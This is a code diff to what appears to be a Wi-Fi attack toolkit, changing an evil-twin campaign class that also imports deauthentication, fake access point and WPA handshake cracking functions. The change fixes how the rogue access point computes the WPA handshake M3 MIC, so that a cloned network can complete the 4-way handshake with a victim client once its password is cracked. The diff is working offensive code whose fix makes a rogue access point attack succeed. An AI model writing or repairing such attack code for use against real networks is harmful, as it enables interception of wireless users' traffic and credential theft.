@@ -14,7 +14,7 @@ from airscope.campaigns.campaign import Campaign
 from airscope.campaigns.eviltwin.fake_ap import FakeAP
 from airscope.crack.external import find_wordlist, iter_candidates
 from airscope.crack.handshake import CrackablePair, crackable_pairs, mic_matches
-from airscope.crack.wpa_psk import eapol_mic, kck, pmk, ptk
+from airscope.crack.wpa_psk import mic_for
 from airscope.dot11 import build_deauth, str_to_mac
 from airscope.dot11.ap import beacon_clone, eapol_m3, eapol_m3_payload
 from airscope.models.handshake import Handshake, HandshakeMessage
@@ -428,10 +428,14 @@ class EvilTwinCampaign(Campaign):
             await asyncio.sleep(_POLL_SEC)
 
     async def _complete_m3(self, client_mac: str, pair: CrackablePair, password: str) -> None:
+        # Derive the AP-side M3 MIC through the same oracle the online check uses (mic_for), so the
+        # twin's 4-way closes with the real PTK: keyed by PMK(ssid, psk), AP = twin BSSID, STA =
+        # client, ANonce from the donor frame, SNonce from the M2 keystone. (This previously
+        # re-inlined the derivation with the ptk() arguments mis-ordered, so the twin emitted an M3
+        # carrying a garbage MIC that no client would accept.)
         payload = eapol_m3_payload(pair.anonce_frame.nonce)
-        mic = eapol_mic(kck(ptk(str_to_mac(self.twin_bssid), str_to_mac(client_mac),
-                                pair.anonce_frame.nonce, pair.mic_frame.nonce,
-                                pmk(self.ssid, password))), payload)
+        mic = mic_for(password, self.ssid, str_to_mac(self.twin_bssid), str_to_mac(client_mac),
+                      pair.anonce_frame.nonce, pair.mic_frame.nonce, payload)
         await self.twin_iface.send_no_wait(
             eapol_m3(str_to_mac(self.twin_bssid), str_to_mac(client_mac),
                      pair.anonce_frame.nonce, mic))
